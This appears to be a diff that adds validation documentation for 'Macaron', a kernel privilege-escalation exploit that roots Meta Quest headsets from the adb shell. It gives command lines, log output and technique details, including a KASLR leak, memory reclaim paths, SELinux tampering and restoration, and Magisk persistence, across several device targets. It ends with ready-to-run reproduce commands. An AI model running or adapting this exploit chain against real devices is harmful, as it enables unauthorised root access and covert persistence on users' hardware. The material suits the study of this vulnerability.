@@ -1,0 +1,273 @@
+# Validation evidence
+
+Test device: Meta Quest 3 (`eureka`), build `53145330044500520`, Android 14, kernel
+`5.10.252-ge3ce31dc3774 #1 SMP PREEMPT`, security patch `2026-10-09`.
+
+Every "final" run below began with `adb shell` as uid 2000 in `u:r:shell:s0`, SELinux
+**Enforcing**, with no `adb root`, no `-k`, no `-u`, and no kprobes. The final Macaron runs
+started from a clean Enforcing boot; each non-Magisk run cleaned up and the Magisk run was
+followed by a reboot. The binary was run from `/data/local/tmp` with target JSONs pushed to
+`/data/local/tmp/targets/`.
+
+Historical logs recorded before the Macaron rename retain the old `q3lpe` / `q3lpe_finalN`
+binary names and the old `q3lpe_root_proof` path; the final exploit is `macaron` and writes
+`/data/local/tmp/macaron_root_proof`.
+
+## 1. Default mode (cleanup, no Magisk) — `final2_default_run.log`
+
+Command:
+
+```
+adb shell /data/local/tmp/q3lpe_final2 -t /data/local/tmp/targets/q3_53145330044500520.json -a 20000
+```
+
+Observed:
+
+- target JSON loaded from disk (`53145330044500520` / `5.10.252-ge3ce31dc3774`, `_text` static `0xffffffc008000000`);
+- KASLR leak via the malformed perf filter;
+- Phase 1 (permissive, initialized=1) at attempt 6129 (31.45 s);
+- perf cred leak `req=168 alloc=192`, call_site `_text+0x20b370`;
+- root at attempt 7815 (38.23 s), `uid=0 euid=0 gid=0 egid=0`, root shell context `u:r:shell:s0`;
+- proof written root-owned with label `u:object_r:shell_data_file:s0`;
+- `[+] SELinux policy reloaded (1327777 bytes, normal SID-preserving path)`;
+- `[+] SELinux restored: enforcing=1 (netpeer=1 openperm=1 extsock=1 alwaysnet=0 cgroup=0 nnp=1 genfs=0 ioctl=0)`;
+- host check after the exploit: `getenforce` = Enforcing, `adb shell` uid 2000, crash buffer
+  empty, proof content `uid=0 euid=0 -- CVE-2026-98276 Quest 3 LPE`.
+
+## 2. Directory auto-select + Magisk post-ex — `final2_magisk_run.log`
+
+Command:
+
+```
+adb shell /data/local/tmp/q3lpe_final2 -t /data/local/tmp/targets -M -a 20000
+```
+
+Observed:
+
+- `auto-selected target /data/local/tmp/targets/q3_53145330044500520.json for build 53145330044500520`;
+- Phase 1 at attempt 1203 (4.76 s); root at attempt 1326 (5.24 s);
+- post-ex assets staged (Magisk APK 6,050,198 B, singularity 14,390 B, postex 2,287 B);
+- `singularity_magisk.sh`: `magiskpolicy --live --magisk applied`, `magiskd up; ver=d5cca8b2:MAGISK:D (30700)`,
+  `done. daemon=up modules=0 manager=installed`, `rc=0`;
+- `postex.sh`: manager installed/up to date, MagiskSU granted to uid 2000 and 0;
+- `[+] Magisk policy load confirmed (magiskpolicy --live)`;
+- `[+] SELinux restored: enforcing=1` with the exact policycaps;
+- `su -c 'id; getenforce'` under Enforcing: `uid=0(root) ... context=u:r:magisk:s0`, `Enforcing`;
+- host check: `adb shell su -c ...` works, manager APK installed
+  (`com.singularity.magisk`), magiskd running, `getenforce` = Enforcing, crash buffer empty.
+
+## 2b. Previous-binary replay — `final3_default_clean_tree.log`
+
+After the workspace cleanup, the tree was rebuilt from scratch and pushed again. The
+resulting binary SHA-256 is
+`f126ff0912ffc1e2a87a96c115703b09147ef1ef7d33dff15ff9b9b9a7e14bff` (the previous
+binary, before the multi-target update), identical to the binary used for the runs above.
+
+Command:
+
+```
+adb shell /data/local/tmp/q3lpe_final3 -t /data/local/tmp/targets/q3_53145330044500520.json -a 20000
+```
+
+Observed: clean boot (uid 2000 shell, Enforcing, ~10 s uptime), target JSON loaded from
+disk, Phase 1 at attempt 3636 (24.57 s), root at attempt 3786 (25.23 s), proof written
+root-owned with label `shell_data_file`, policy reloaded 1,327,777 bytes, Enforcing
+restored with the exact policy capabilities, empty crash buffer, proof content
+`uid=0 euid=0 -- CVE-2026-98276 Quest 3 LPE`. A fresh boot afterwards shows `su` is not
+available (Magisk is tmpfs-only; the manager APK stays installed).
+
+## 2c. Multi-target update — final4 logs
+
+The target loader was made aware of per-kernel KASLR registers, a generic
+`sk_data_ready` target, the 4.19 `selinux_state` layout and CFI/io_uring feature flags.
+The pre-rename `q3lpe` SHA-256 is
+`5f3952d2caf957a1de8f33fee9419e93f8a61f23f358323519efa18f7546e407`. Four target JSONs
+(Quest 3, Quest 3S, Quest 2, Quest Pro) were pushed to `/data/local/tmp/targets/`.
+
+### Default (`final4_default_multitarget.log`)
+
+```
+adb shell /data/local/tmp/q3lpe_final4 -t /data/local/tmp/targets/q3_53145330044500520.json -a 20000
+```
+
+Observed: target JSON loaded; `kernel=5.10.252-ge3ce31dc3774 ... cfi=1 io_uring=1
+kaslr_reg=x28`; KASLR `x28 -> _text`; Phase 1 at attempt 24 (0.10 s); root at attempt 118
+(0.50 s); proof written root-owned; policy reloaded (1,345,275 B); Enforcing restored with
+exact caps; crash buffer empty.
+
+### Directory auto-select with four targets (`final4_dir_autoselect_4targets.log`)
+
+```
+adb shell /data/local/tmp/q3lpe_final4 -t /data/local/tmp/targets -a 20000
+```
+
+With all four JSONs present, it printed `auto-selected target
+/data/local/tmp/targets/q3_53145330044500520.json for build 53145330044500520`, then
+rooted at attempt 1044 (4.30 s); cleanup/proof checks passed. The Quest 2 and Quest Pro
+JSONs were also passed explicitly on Quest 3 and both were refused by the io_uring gate
+before any kernel changes:
+
+```
+[-] target ... has no io_uring (CONFIG_IO_URING / io_uring_setup absent).
+[-] The current chain's order-3 SQE reclaim requires io_uring; this kernel is not supported
+    without a different reclaim primitive.
+```
+
+### Magisk post-ex (`final4_magisk.log`)
+
+```
+adb shell /data/local/tmp/q3lpe_final4 -t /data/local/tmp/targets/q3_53145330044500520.json -M -a 20000
+```
+
+Observed: root at attempt 2175 (8.92 s); assets staged; `singularity_magisk.sh` reported
+Magisk already active from the preceding work (magiskd running / tmpfs present), so it
+returned without a fresh policy load. `q3lpe` did not see `sl_magisk_sepolicy=ok`, printed
+the conservative warning, re-read the live (Magisk-patched) policy, and re-applied
+Enforcing. `su -c 'id; getenforce'` still returned uid 0 / `u:r:magisk:s0` / Enforcing.
+The device was rebooted afterwards; final check: uid 2000, Enforcing, no `su`, proof
+`uid=0 euid=0 -- CVE-2026-98276 Quest 3 LPE`, crash buffer empty. The already-active case
+emits misleading warning text, but the Magisk result is working; the normal fresh-Magisk
+startup path was validated in `final2_magisk_run.log`.
+
+The Quest 2/Pro io_uring rejection shown above applied to this pre-rename revision. Those
+targets now use the AF_UNIX stream order-3 reclaim described in section 2d.
+
+## 2d. Macaron rename + 4.19 AF_UNIX reclaim — pre-default-switch logs
+
+The exploit was renamed to **Macaron** (`macaron`, source `macaron.c`,
+proof `/data/local/tmp/macaron_root_proof`). The source was extended with a second order-3
+reclaim for the 4.19 Quest 2/Pro kernels: a 32 KB `AF_UNIX SOCK_STREAM` send allocates an
+skb with zero linear data and one order-3 page fragment. The target JSONs gained
+`kernel.features.af_unix_stream`; `--reclaim auto|io_uring|af_unix` selects the mode
+(at this point auto still chose io_uring when available). An explicit target file with a
+mismatched `device.build_incremental` is refused.
+
+The pre-switch Macaron SHA-256 was
+`952de89fa953d74bb68027ce11352048d855107a6510d30fcb67a3b25c50a6da`.
+
+### Pre-switch default (auto → io_uring) — `macaron_default_q3.log`
+
+```
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets/q3_53145330044500520.json -a 20000
+```
+
+Observed: `af_unix_stream=1 reclaim=io_uring_sqe`; Phase 1 at attempt 409 (1.68 s); root at
+attempt 620 (2.54 s); policy reloaded (1,327,777 bytes); Enforcing restored with exact caps;
+proof `uid=0 euid=0 -- CVE-2026-98276 Macaron`; crash buffer empty.
+
+### Pre-switch forced AF_UNIX path — `macaron_afunix_q3.log`
+
+```
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets/q3_53145330044500520.json --reclaim af_unix -a 20000
+```
+
+Observed: `reclaim=af_unix_stream`; Phase 1 at attempt 357 (1.44 s); root at attempt 846
+(3.43 s); cleanup exact; proof OK. This validates the AF_UNIX stream order-3 reclaim, user
+data placement and cleanup on a live 5.10 kernel, independently of the 4.19 SLUB behavior.
+
+### Pre-switch four-target directory auto-select — `macaron_dir_4targets_q3.log`
+
+```
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets -a 20000
+```
+
+With Quest 3, Quest 3S, Quest 2 and Quest Pro JSONs present, it auto-selected the Quest 3
+target for build `53145330044500520`; root at attempt 212 (0.87 s); cleanup/proof passed.
+Passing the Quest 2 target explicitly on Quest 3 was refused:
+
+```
+[-] target build 52371960030000150 != device build 53145330044500520; refusing to run a
+    firmware-specific target on the wrong device
+```
+
+### Pre-switch Magisk post-ex — `macaron_magisk_q3.log`
+
+```
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets -M -a 20000
+```
+
+Observed: root at attempt 551 (2.28 s); fresh Singularity Magisk startup, `magiskpolicy
+--live --magisk applied`, `magiskd up`, manager installed, MagiskSU granted to uid 2000/0;
+`[+] Magisk policy load confirmed (magiskpolicy --live)`; SELinux restored to Enforcing
+with exact caps; `su -c 'id; getenforce'` returned uid 0 / `u:r:magisk:s0` / Enforcing.
+After rebooting: uid 2000, Enforcing, `su` and `magiskd` absent, `macaron_root_proof`
+intact.
+
+The 4.19 Quest 2/Pro target JSONs implement the same AF_UNIX reclaim (`io_uring=false`,
+`af_unix_stream=true`); no Quest 2/Pro hardware was available for end-to-end runs. The
+exact Quest 2/Pro source trees, ODM SELinux policies and compiled `unix_stream_sendmsg`
+path were verified statically; see [`STATIC_VERIFICATION.md`](STATIC_VERIFICATION.md).
+
+The reclaim benchmark (19 runs per mode on Quest 3) is in
+[`RECLAIM_BENCHMARK.md`](RECLAIM_BENCHMARK.md), with per-run logs under
+`docs/validation/macaron_bench/`. AF_UNIX was faster in the sample (median root time
+3.87 s vs 4.72 s) and completed 19/19 cleanly; io_uring had two device reboots in 19 runs.
+After this benchmark the automatic default was switched to AF_UNIX.
+
+## 2e. Final Macaron — AF_UNIX default
+
+`select_reclaim_mode()` now prefers the AF_UNIX stream path whenever the target advertises
+`kernel.features.af_unix_stream`; `--reclaim io_uring` remains an explicit opt-in for the
+5.10 targets. The final Macaron SHA-256 is
+`50a43a4e37ca9ece04a13658f0cf4ce3eea7968659ce76f6526722ef07a3748a`.
+
+### Default (auto → AF_UNIX) — `macaron_default_afunix_q3.log`
+
+```
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets/q3_53145330044500520.json -a 20000
+```
+
+Observed: `reclaim=af_unix_stream`; Phase 1 at attempt 390 (1.60 s); root at attempt 743
+(3.05 s); policy reloaded; Enforcing restored with exact caps; proof
+`uid=0 euid=0 -- CVE-2026-98276 Macaron`; crash buffer empty.
+
+### io_uring override — `macaron_io_uring_override_q3.log`
+
+```
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets/q3_53145330044500520.json --reclaim io_uring -a 20000
+```
+
+Observed: `reclaim=io_uring_sqe`; Phase 1 at attempt 29 (0.12 s); root at attempt 90
+(0.38 s); cleanup exact. The older path remains available and functional.
+
+### Magisk post-ex with AF_UNIX default — `macaron_magisk_afunix_q3.log`
+
+```
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets -M -a 20000
+```
+
+Observed: auto-selected Quest 3 and `reclaim=af_unix_stream`; Phase 1 at attempt 1029
+(4.13 s); root at attempt 1165 (4.68 s); fresh Singularity Magisk startup, policy load
+confirmed, magiskd up, MagiskSU granted to uid 2000/0; `su` uid 0 under Enforcing. After
+rebooting: uid 2000, Enforcing, `su`/`magiskd` absent, `macaron_root_proof` intact.
+
+## 3. Supporting development runs
+
+| Log | What it shows |
+|---|---|
+| `cleanup4_selinux_reload.log` | First successful cleanup path using the permissive-but-initialized Phase 1: normal policy reload (`dd` 1,327,777 bytes) + `setenforce 1`, exact caps, no crash buffer. |
+| `magisk_postex_test.log` | Magisk startup with embedded/temp assets; `pm install` failed while system_server was restarting, then manager install succeeded via `su` -> motivated the package-service retry in `postex.sh`. |
+| `kprobe_fake_path_trace.log` | Kernel kprobe trace proving the race win (`inet_release flags=0x180`) reaches the fake sock path and `udp_lib_unhash` with `pprev=cred+56 next=cap_val ref=0x100`. |
+
+## Historical failed attempt (do not repeat)
+
+An earlier cleanup approach zeroed `selinux_state.initialized` (to 0), made SELinux
+permissive, then reloaded the policy while still uninitialized. `security_load_policy()`
+treats that as a "first load" with an old policy still installed: the new SID table does not
+contain runtime SIDs, and `setenforce 1` then destabilised the framework (`system_server`
+`NetworkStats` fatal exception / device reboot). The final design keeps `initialized=1`
+throughout (the Phase 1 portaddr write sets it) and reloads through the normal
+SID-converting path. This is why the Phase 1 fake-page layout differs from the original
+validation logs.
+
+## Reproduce
+
+```
+adb push macaron /data/local/tmp/macaron
+adb shell chmod 755 /data/local/tmp/macaron
+adb shell mkdir -p /data/local/tmp/targets
+adb push targets/*.json /data/local/tmp/targets/
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets
+# optional Magisk post-ex:
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets -M
+```
